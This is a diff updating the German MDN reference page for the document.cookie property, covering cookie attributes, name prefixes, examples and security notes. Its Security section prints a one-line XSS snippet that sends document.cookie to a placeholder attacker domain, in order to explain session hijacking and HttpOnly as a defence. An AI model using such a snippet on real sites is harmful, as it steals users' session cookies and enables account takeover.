@@ -3,77 +3,81 @@ title: "Dokument: cookie-Eigenschaft"
 short-title: cookie
 slug: Web/API/Document/cookie
 l10n:
-  sourceCommit: 5ef5a171a41dbcb48c953cc3c98c1237566796e9
+  sourceCommit: 6f74293df316e3eadc028da68c6027d5ce504768
 ---
 
 {{APIRef("DOM")}}
 
-Die [`Document`](/de/docs/Web/API/Document)-Eigenschaft `cookie` ermöglicht das Lesen und Schreiben von [Cookies](/de/docs/Web/HTTP/Guides/Cookies), die mit dem Dokument verknüpft sind.
+Mit der Eigenschaft `cookie` von [`Document`](/de/docs/Web/API/Document) können Sie die mit dem Dokument verknüpften [Cookies](/de/docs/Web/HTTP/Guides/Cookies) lesen und schreiben.
 Sie dient als Getter und Setter für die tatsächlichen Werte der Cookies.
 
 > [!NOTE]
-> Das `document.cookie` kann eine Quelle von Leistungsproblemen sein, da es sich um eine synchrone API handelt, die den Haupt-Thread blockiert, wenn Cookies über Prozesse hinweg gelesen oder I/O-Operationen durchgeführt werden. Entwickler sollten nach Möglichkeit die asynchrone [Cookie Store API](/de/docs/Web/API/Cookie_Store_API) verwenden, um Cookies zu verwalten.
+> `document.cookie` kann Leistungsprobleme verursachen, da es sich um eine synchrone API handelt. Beim Lesen von Cookies über Prozessgrenzen hinweg oder bei E/A-Operationen blockiert sie den Hauptthread. Entwickler sollten nach Möglichkeit die asynchrone [Cookie Store API](/de/docs/Web/API/Cookie_Store_API) verwenden, um Cookies zu verwalten.
 
 ## Wert
 
-Ein String, der eine durch Semikolon getrennte Liste aller Cookies (d.h. `key=value`-Paare) enthält.
-Beachten Sie, dass jedes _key_ und _value_ von Leerzeichen (Leer- und Tabulatorzeichen) umgeben sein kann: Tatsächlich verlangt {{RFC(6265)}} ein einzelnes Leerzeichen nach jedem Semikolon, aber einige User Agents halten sich möglicherweise nicht daran.
+Ein String mit einer durch Semikolons getrennten Liste aller Cookies (d.h. `key=value`-Paare).
+Beachten Sie, dass jeder _Schlüssel_ und jeder _Wert_ von Whitespace (Leerzeichen und Tabulatorzeichen) umgeben sein kann: {{RFC(6265)}} schreibt zwar ein einzelnes Leerzeichen nach jedem Semikolon vor, manche User-Agents halten sich jedoch möglicherweise nicht daran.
 
-Sie können dieser Eigenschaft auch einen String in der Form `"key=value"` zuweisen, um das Cookie festzulegen/zu aktualisieren. Beachten Sie, dass Sie mit dieser Methode nur ein einziges Cookie gleichzeitig festlegen/aktualisieren können. Berücksichtigen Sie auch, dass:
+Wenn das Dokument nicht über HTTP oder HTTPS geladen wurde, etwa wenn eine Seite aus einer lokalen Datei mit einer `file:`-URL geöffnet wurde, ist der Wert immer ein leerer String. Eine Zuweisung an die Eigenschaft hat dann keine Wirkung.
+Dasselbe gilt für ein Dokument, das nicht in einem Fenster oder Frame angezeigt wird, beispielsweise eines, das mit [`DOMImplementation.createHTMLDocument()`](/de/docs/Web/API/DOMImplementation/createHTMLDocument) erstellt wurde.
+Um Seiten, die Cookies verwenden, auf Ihrem eigenen Computer zu testen, stellen Sie sie über einen [lokalen Testserver](/de/docs/Learn_web_development/Howto/Tools_and_setup/set_up_a_local_testing_server) bereit.
 
-- Jeder der folgenden Cookie-Attributwerte optional auf das Schlüssel-Wert-Paar folgen kann, wobei jeder durch ein Semikolon getrennt ist:
-  - `;domain=domain` (z.B. `example.com` oder `subdomain.example.com`): Der Host, an den das Cookie gesendet wird.
-    Wenn nicht angegeben, ist der Standard der Hostanteil des aktuellen Dokumentstandorts, und das Cookie ist auf Subdomains nicht verfügbar.
-    Wenn eine Domain angegeben ist, sind Subdomains immer enthalten.
-    Entgegen früherer Spezifikationen werden führende Punkte in Domainnamen ignoriert, aber Browser können es ablehnen, das Cookie zu setzen, das solche Punkte enthält.
+Sie können dieser Eigenschaft auch einen String der Form `"key=value"` zuweisen, um das angegebene Cookie zu setzen oder zu aktualisieren. Beachten Sie, dass Sie mit dieser Methode jeweils nur ein einzelnes Cookie setzen oder aktualisieren können. Berücksichtigen Sie außerdem Folgendes:
+
+- Auf das Schlüssel-Wert-Paar können optional die folgenden Cookie-Attributwerte folgen, jeweils eingeleitet durch ein Semikolon:
+  - `;domain=domain` (z. B. `example.com` oder `subdomain.example.com`): Der Host, an den das Cookie gesendet wird.
+    Wenn kein Wert angegeben wird, wird standardmäßig der Hostteil der Adresse des aktuellen Dokuments verwendet. Das Cookie ist dann auf Subdomains nicht verfügbar.
+    Wird eine Domain angegeben, sind Subdomains immer eingeschlossen.
+    Anders als in früheren Spezifikationen werden führende Punkte in Domainnamen ignoriert. Browser können sich jedoch weigern, ein Cookie zu setzen, dessen Domainname solche Punkte enthält.
 
     > [!NOTE]
     > Die Domain _muss_ mit der Domain des JavaScript-Ursprungs übereinstimmen.
-    > Cookies, die auf fremde Domains gesetzt werden, werden stillschweigend ignoriert.
+    > Der Versuch, Cookies für fremde Domains zu setzen, wird ohne Fehlermeldung ignoriert.
 
   - `;expires=date-in-UTCString-format`: Das Ablaufdatum des Cookies. Wenn weder `expires` noch `max-age` angegeben ist, läuft es am Ende der Sitzung ab.
 
     > [!WARNING]
-    > Wenn der Schutz der Privatsphäre der Benutzer eine Rolle spielt, ist es wichtig, dass jede Webanwendung die Cookie-Daten nach einer bestimmten Zeitspanne ungültig macht, anstatt sich darauf zu verlassen, dass der Browser dies tut.
-    > Viele Browser erlauben es Benutzern, anzugeben, dass Cookies niemals ablaufen sollten, was nicht unbedingt sicher ist.
+    > Wenn der Schutz der Privatsphäre der Benutzer wichtig ist, sollte jede Webanwendung Cookie-Daten nach einer bestimmten Zeitspanne ungültig machen, statt sich dabei auf den Browser zu verlassen.
+    > Viele Browser erlauben Benutzern festzulegen, dass Cookies nie ablaufen, was nicht unbedingt sicher ist.
 
-    Siehe {{jsxref("Date.toUTCString()")}} für Hilfe beim Formatieren dieses Werts.
+    Hilfe beim Formatieren dieses Werts finden Sie unter {{jsxref("Date.toUTCString()")}}.
 
-  - `;max-age=max-age-in-seconds`: Die maximale Lebensdauer des Cookies in Sekunden (z.B. `60*60*24*365` oder 31536000 für ein Jahr).
+  - `;max-age=max-age-in-seconds`: Die maximale Lebensdauer des Cookies in Sekunden (z. B. `60*60*24*365` oder 31536000 für ein Jahr).
 
-  - `;partitioned`: Gibt an, dass das Cookie in partitioniertem Speicher gespeichert werden soll. Weitere Details finden Sie unter [Cookies Having Independent Partitioned State (CHIPS)](/de/docs/Web/Privacy/Guides/Third-party_cookies/Partitioned_cookies).
+  - `;partitioned`: Gibt an, dass das Cookie in partitioniertem Speicher gespeichert werden soll. Weitere Einzelheiten finden Sie unter [Cookies Having Independent Partitioned State (CHIPS)](/de/docs/Web/Privacy/Guides/Third-party_cookies/Partitioned_cookies).
 
-  - `;path=path`: Der Wert des `Path`-Attributs des Cookies (siehe [Definieren, wo Cookies gesendet werden](/de/docs/Web/HTTP/Guides/Cookies#define_where_cookies_are_sent) für weitere Informationen).
+  - `;path=path`: Der Wert des `Path`-Attributs des Cookies (weitere Informationen finden Sie unter [Festlegen, wohin Cookies gesendet werden](/de/docs/Web/HTTP/Guides/Cookies#define_where_cookies_are_sent)).
 
-  - `;samesite`: Das `SameSite`-Attribut eines {{httpheader("Set-Cookie")}}-Headers kann von einem Server gesetzt werden, um festzulegen, wann das Cookie gesendet wird. Mögliche Werte sind `lax`, `strict` oder `none` (siehe auch [Steuerung von Drittanbieter-Cookies mit `SameSite`](/de/docs/Web/HTTP/Guides/Cookies#controlling_third-party_cookies_with_samesite)).
-    - Der Wert `lax` sendet das Cookie für alle gleichseitigen Anfragen und Navigations-GET-Anfragen auf oberster Ebene.
-      Dies reicht aus, um Benutzer zu verfolgen, verhindert aber viele {{Glossary("CSRF", "Cross-Site Request Forgery")}} (CSRF)-Angriffe.
+  - `;samesite`: Das `SameSite`-Attribut eines {{httpheader("Set-Cookie")}}-Headers kann vom Server gesetzt werden, um festzulegen, wann das Cookie gesendet wird. Mögliche Werte sind `lax`, `strict` und `none` (siehe auch [Drittanbieter-Cookies mit `SameSite` steuern](/de/docs/Web/HTTP/Guides/Cookies#controlling_third-party_cookies_with_samesite)).
+    - Beim Wert `lax` wird das Cookie bei allen Same-Site-Anfragen und bei GET-Anfragen im Rahmen einer Top-Level-Navigation gesendet.
+      Das reicht für das Tracking von Benutzern aus, verhindert aber viele {{Glossary("CSRF", "Cross-Site-Request-Forgery")}}-Angriffe (CSRF).
       Dies ist der Standardwert in modernen Browsern.
-    - Der Wert `strict` verhindert, dass das Cookie vom Browser an die Zielsite in allen plattformübergreifenden Browsing-Kontexten gesendet wird, selbst beim Folgen eines regulären Links.
-    - Der Wert `none` gibt ausdrücklich an, dass keine Einschränkungen angewendet werden.
-      Das Cookie wird bei allen Anfragen gesendet – sowohl plattformübergreifend als auch gleichseitig.
+    - Der Wert `strict` verhindert, dass der Browser das Cookie in Cross-Site-Browsing-Kontexten an die Zielseite sendet, selbst wenn einem gewöhnlichen Link gefolgt wird.
+    - Der Wert `none` legt ausdrücklich fest, dass keine Einschränkungen gelten.
+      Das Cookie wird bei allen Anfragen gesendet – sowohl bei Cross-Site- als auch bei Same-Site-Anfragen.
 
-  - `;secure`: Gibt an, dass das Cookie nur über ein sicheres Protokoll übertragen werden sollte.
+  - `;secure`: Legt fest, dass das Cookie nur über ein sicheres Protokoll übertragen werden darf.
 
-- Der Cookie-Wert-String kann {{jsxref("Global_Objects/encodeURIComponent", "encodeURIComponent()")}} verwenden, um sicherzustellen, dass der String keine Kommas, Semikolons oder Leerzeichen enthält (die in Cookie-Werten nicht zulässig sind).
-- Der Cookie-Name kann ein Präfix haben, das bei unterstützenden User Agents spezifische Einschränkungen auf die Attribute des Cookies imposiert. Alle Cookie-Präfixe beginnen mit einem doppelten Unterstrich (`__`) und enden mit einem Bindestrich (`-`). Die folgenden Präfixe sind definiert:
-  - **`__Secure-`**: Cookies mit Namen, die mit `__Secure-` beginnen, müssen mit dem `Secure`-Attribut von einer sicheren Seite (HTTPS) gesetzt werden.
-  - **`__Host-`**: Cookies mit Namen, die mit `__Host-` beginnen, müssen mit dem `Secure`-Attribut von einer sicheren Seite (HTTPS) gesetzt werden. Außerdem dürfen sie kein `Domain`-Attribut angegeben haben, und das `Path`-Attribut muss auf `/` gesetzt sein. Dies garantiert, dass solche Cookies nur an den Host gesendet werden, der sie gesetzt hat, und nicht an einen anderen Host auf der Domain. Es garantiert auch, dass sie hostweit gesetzt werden und auf keinem Pfad auf diesem Host überschrieben werden können. Diese Kombination ergibt ein Cookie, das so nah wie möglich daran ist, den Ursprung als Sicherheitsgrenze zu behandeln.
-  - **`__Http-`**: Cookies mit Namen, die mit `__Http-` beginnen, müssen mit dem `Secure`-Flag von einer sicheren Seite (HTTPS) gesetzt werden und außerdem muss das `HttpOnly`-Attribut gesetzt sein, um zu beweisen, dass sie über den `Set-Cookie`-Header gesetzt wurden (sie können nicht über JavaScript-Funktionen wie `Document.cookie` oder die [Cookie Store API](/de/docs/Web/API/Cookie_Store_API) gesetzt oder geändert werden).
-  - **`__Host-Http-`**: Cookies mit Namen, die mit `__Host-Http-` beginnen, müssen mit dem `Secure`-Flag von einer sicheren Seite (HTTPS) gesetzt werden und müssen das `HttpOnly`-Attribut gesetzt haben, um zu beweisen, dass sie über den `Set-Cookie`-Header gesetzt wurden. Darüber hinaus haben sie auch die gleichen Einschränkungen wie Cookies mit `__Host-`-Präfix. Diese Kombination ergibt ein Cookie, das so nah wie möglich daran ist, den Ursprung als Sicherheitsgrenze zu behandeln und gleichzeitig sicherzustellen, dass Entwicklern und Serverbetreibern klar ist, dass sein Umfang auf HTTP-Anfragen beschränkt ist.
-
-  > [!NOTE]
-  > Der Bindestrich wird als Teil des Präfixes betrachtet.
+- Für den String des Cookie-Werts kann {{jsxref("Global_Objects/encodeURIComponent", "encodeURIComponent()")}} verwendet werden, um sicherzustellen, dass er keine Kommata, Semikolons oder Whitespace enthält, die in Cookie-Werten nicht zulässig sind.
+- Der Cookie-Name kann ein Präfix haben, das in unterstützenden User-Agents bestimmte Einschränkungen für die Attribute des Cookies vorgibt. Alle Cookie-Präfixe beginnen mit einem doppelten Unterstrich (`__`) und enden mit einem Bindestrich (`-`). Die folgenden Präfixe sind definiert:
+  - **`__Secure-`**: Cookies, deren Namen mit `__Secure-` beginnen, müssen von einer sicheren Seite (HTTPS) mit dem Attribut `Secure` gesetzt werden.
+  - **`__Host-`**: Cookies, deren Namen mit `__Host-` beginnen, müssen von einer sicheren Seite (HTTPS) mit dem Attribut `Secure` gesetzt werden. Außerdem darf für sie kein `Domain`-Attribut angegeben sein, und das `Path`-Attribut muss auf `/` gesetzt sein. Dadurch wird gewährleistet, dass solche Cookies nur an den Host gesendet werden, der sie gesetzt hat, und nicht an andere Hosts der Domain. Zudem gilt das Cookie damit für den gesamten Host und kann auf keinem Pfad dieses Hosts überschrieben werden. Diese Kombination kommt der Behandlung des Ursprungs als Sicherheitsgrenze so nahe wie möglich.
+  - **`__Http-`**: Cookies, deren Namen mit `__Http-` beginnen, müssen von einer sicheren Seite (HTTPS) mit dem Flag `Secure` gesetzt werden. Zusätzlich muss das Attribut `HttpOnly` gesetzt sein, um nachzuweisen, dass sie über den `Set-Cookie`-Header gesetzt wurden. Sie können nicht über JavaScript-Funktionen wie `Document.cookie` oder die [Cookie Store API](/de/docs/Web/API/Cookie_Store_API) gesetzt oder geändert werden.
+  - **`__Host-Http-`**: Cookies, deren Namen mit `__Host-Http-` beginnen, müssen von einer sicheren Seite (HTTPS) mit dem Flag `Secure` gesetzt werden. Zudem muss das Attribut `HttpOnly` gesetzt sein, um nachzuweisen, dass sie über den `Set-Cookie`-Header gesetzt wurden. Darüber hinaus gelten für sie dieselben Einschränkungen wie für Cookies mit dem Präfix `__Host-`. Diese Kombination kommt der Behandlung des Ursprungs als Sicherheitsgrenze so nahe wie möglich und stellt zugleich sicher, dass Entwickler und Serverbetreiber wissen, dass der Geltungsbereich des Cookies auf HTTP-Anfragen beschränkt ist.
 
   > [!NOTE]
-  > Diese Flags können nur mit dem `secure`-Attribut gesetzt werden.
+  > Der Bindestrich gilt als Teil des Präfixes.
+
+  > [!NOTE]
+  > Diese Flags können nur mit dem Attribut `secure` gesetzt werden.
 
 > [!NOTE]
-> Die `document.cookie`-Eigenschaft ist eine [Accessor-Eigenschaft](/de/docs/Web/JavaScript/Reference/Global_Objects/Object/defineProperty#description) mit nativen _Setter_- und _Getter_-Funktionen und ist folglich _keine_ [Daten-Eigenschaft](/de/docs/Web/JavaScript/Reference/Global_Objects/Object/defineProperty#description) mit einem Wert: was Sie schreiben, ist nicht dasselbe wie das, was Sie lesen, alles wird immer vom JavaScript-Interpreter vermittelt.
+> Die Eigenschaft `document.cookie` ist eine [Accessor-Eigenschaft](/de/docs/Web/JavaScript/Reference/Global_Objects/Object/defineProperty#description) mit nativen _Setter_- und _Getter_-Funktionen und folglich _keine_ [Dateneigenschaft](/de/docs/Web/JavaScript/Reference/Global_Objects/Object/defineProperty#description) mit einem Wert: Was Sie schreiben, ist nicht dasselbe wie das, was Sie lesen. Jeder Zugriff wird stets vom JavaScript-Interpreter vermittelt.
 
 ## Beispiele
 
-### Beispiel 1: Einfache Nutzung
+### Beispiel 1: Einfache Verwendung
 
 ```html
 <button id="show">Show cookies</button>
@@ -141,10 +145,10 @@ clearBtn.addEventListener("click", () => {
 
 {{EmbedLiveSample('Example_2_Get_a_sample_cookie_named_test2', 200, 72)}}
 
-### Beispiel 3: Etwas nur einmal tun
+### Beispiel 3: Etwas nur einmal ausführen
 
-Um den folgenden Code zu verwenden, ersetzen Sie bitte alle Vorkommen des Wortes
-`doSomethingOnlyOnce` (der Name des Cookies) durch einen benutzerdefinierten Namen.
+Um den folgenden Code zu verwenden, ersetzen Sie bitte jedes Vorkommen von
+`doSomethingOnlyOnce` (dem Namen des Cookies) durch einen eigenen Namen.
 
 ```html
 <button id="do-once">Only do something once</button>
@@ -215,7 +219,7 @@ clearBtn.addEventListener("click", () => {
 
 {{EmbedLiveSample('Example_4_Reset_the_previous_cookie', 200, 72)}}
 
-### Beispiel 5: Existenz eines Cookies überprüfen
+### Beispiel 5: Prüfen, ob ein Cookie vorhanden ist
 
 ```html
 <button id="check">Check a cookie exists</button>
@@ -252,7 +256,7 @@ clearBtn.addEventListener("click", () => {
 
 {{EmbedLiveSample('Example_5_Check_a_cookie_existence', 200, 72)}}
 
-### Beispiel 6: Überprüfen, dass ein Cookie einen bestimmten Wert hat
+### Beispiel 6: Prüfen, ob ein Cookie einen bestimmten Wert hat
 
 ```html
 <button id="check">Check that a cookie has a specific value</button>
@@ -281,32 +285,32 @@ clearBtn.addEventListener("click", () => {
 
 ## Sicherheit
 
-Es ist wichtig zu beachten, dass das `path`-Attribut _nicht_ vor unbefugtem Lesen des Cookies von einem anderen Pfad schützt.
-Es kann leicht umgangen werden, indem im DOM beispielsweise ein verstecktes {{HTMLElement("iframe")}}-Element mit dem Pfad des Cookies erstellt wird, dann auf die `contentDocument.cookie`-Eigenschaft dieses iframes zugegriffen wird.
-Der einzige Weg, das Cookie zu schützen, besteht darin, eine andere Domain oder Subdomain zu verwenden, aufgrund der [Same-Origin-Policy](/de/docs/Web/Security/Defenses/Same-origin_policy).
+Beachten Sie, dass das Attribut `path` _nicht_ davor schützt, dass ein Cookie unbefugt von einem anderen Pfad aus gelesen wird.
+Diese Einschränkung lässt sich mithilfe des DOM leicht umgehen, beispielsweise indem ein verborgenes {{HTMLElement("iframe")}}-Element mit dem Pfad des Cookies erstellt und anschließend auf die Eigenschaft `contentDocument.cookie` dieses iframes zugegriffen wird.
+Aufgrund der [Same-Origin-Policy](/de/docs/Web/Security/Defenses/Same-origin_policy) lässt sich das Cookie nur durch die Verwendung einer anderen Domain oder Subdomain schützen.
 
-Cookies werden häufig in Webanwendungen verwendet, um einen Benutzer und seine authentifizierte Sitzung zu identifizieren.
-Das Stehlen eines Cookies von einer Webanwendung führt zur Entführung der authentifizierten Sitzung des Benutzers.
-Häufige Methoden zum Stehlen von Cookies umfassen den Einsatz von [Social Engineering](<https://en.wikipedia.org/wiki/Social_engineering_(security)>) oder das Ausnutzen einer {{Glossary("Cross-site_scripting", "Cross-Site Scripting")}} (XSS)-Schwachstelle in der Anwendung -
+Cookies werden in Webanwendungen häufig verwendet, um einen Benutzer und dessen authentifizierte Sitzung zu identifizieren.
+Wenn ein Cookie aus einer Webanwendung gestohlen wird, kann die Sitzung des authentifizierten Benutzers übernommen werden.
+Zu den üblichen Methoden zum Diebstahl von Cookies gehören [Social Engineering](<https://en.wikipedia.org/wiki/Social_engineering_(security)>) und das Ausnutzen einer {{Glossary("Cross-site_scripting", "Cross-Site-Scripting")}}-Schwachstelle (XSS) in der Anwendung:
 
 ```js
 new Image().src = `http://www.evil-domain.com/steal-cookie.php?cookie=${document.cookie}`;
 ```
 
-Das `HTTPOnly`-Cookie-Attribut kann helfen, diesen Angriff zu mildern, indem es den Zugriff auf Cookie-Werte über JavaScript verhindert.
-Lesen Sie mehr über [Cookies und Sicherheit](https://humanwhocodes.com/blog/2009/05/12/cookies-and-security/).
+Das Cookie-Attribut `HTTPOnly` kann dazu beitragen, diesen Angriff abzuschwächen, indem es den Zugriff auf den Cookie-Wert über JavaScript verhindert.
+Weitere Informationen finden Sie unter [Cookies and Security](https://humanwhocodes.com/blog/2009/05/12/cookies-and-security/).
 
 ## Hinweise
 
-- Ab Firefox 2 ist ein besserer Mechanismus für die clientseitige Speicherung verfügbar - [WHATWG DOM Storage](/de/docs/Web/API/Web_Storage_API).
+- Seit Firefox 2 steht mit [WHATWG DOM Storage](/de/docs/Web/API/Web_Storage_API) ein besserer Mechanismus für die clientseitige Speicherung zur Verfügung.
 - Sie können ein Cookie löschen, indem Sie seine Ablaufzeit auf null setzen.
-- Bedenken Sie, dass je mehr Cookies Sie haben, desto mehr Daten zwischen dem Server und dem Client für jede Anfrage übertragen werden.
-  Dies macht jede Anfrage langsamer.
-  Es wird dringend empfohlen, [WHATWG DOM Storage](/de/docs/Web/API/Web_Storage_API) zu verwenden, wenn Sie "nur klientseitige" Daten speichern möchten.
-- [RFC 2965](https://datatracker.ietf.org/doc/html/rfc2965) (Abschnitt 5.3, "Implementation Limits") gibt an, dass es **keine maximale Länge** für die Größe des Schlüssel- oder Wert-Strings eines Cookies geben sollte, und ermutigt Implementierungen, **beliebig große Cookies** zu unterstützen.
-  Die maximale Implementierung in jedem Browser wird zwangsläufig unterschiedlich sein, daher konsultieren Sie die Dokumentation des jeweiligen Browsers.
+- Bedenken Sie: Je mehr Cookies Sie haben, desto mehr Daten werden bei jeder Anfrage zwischen Server und Client übertragen.
+  Dadurch wird jede Anfrage langsamer.
+  Wenn Sie Daten speichern möchten, die nur auf dem Client benötigt werden, wird die Verwendung von [WHATWG DOM Storage](/de/docs/Web/API/Web_Storage_API) dringend empfohlen.
+- [RFC 2965](https://datatracker.ietf.org/doc/html/rfc2965) (Abschnitt 5.3, „Implementation Limits“) legt fest, dass es **keine maximale Länge** für den Schlüssel oder Wert eines Cookies geben sollte, und ermutigt Implementierungen, **beliebig große Cookies** zu unterstützen.
+  Die maximale Größe unterscheidet sich zwangsläufig je nach Browserimplementierung. Ziehen Sie daher die Dokumentation des jeweiligen Browsers zurate.
 
-Der Grund für die Asymmetrie zwischen dem Abrufen und Festlegen der `document.cookie`-Accessor-Eigenschaft liegt in der Client-Server-Natur von Cookies, die sich von anderen Client-Client-Speichermethoden unterscheidet (wie z.B. [localStorage](/de/docs/Web/API/Web_Storage_API)):
+Der Unterschied zwischen dem Lesen und dem Setzen der Accessor-Eigenschaft `document.cookie` liegt in der Client-Server-Natur von Cookies, die sich von anderen Methoden zur Speicherung auf dem Client (wie beispielsweise [localStorage](/de/docs/Web/API/Web_Storage_API)) unterscheidet:
 
 - Der Server weist den Client an, ein Cookie zu speichern:
 
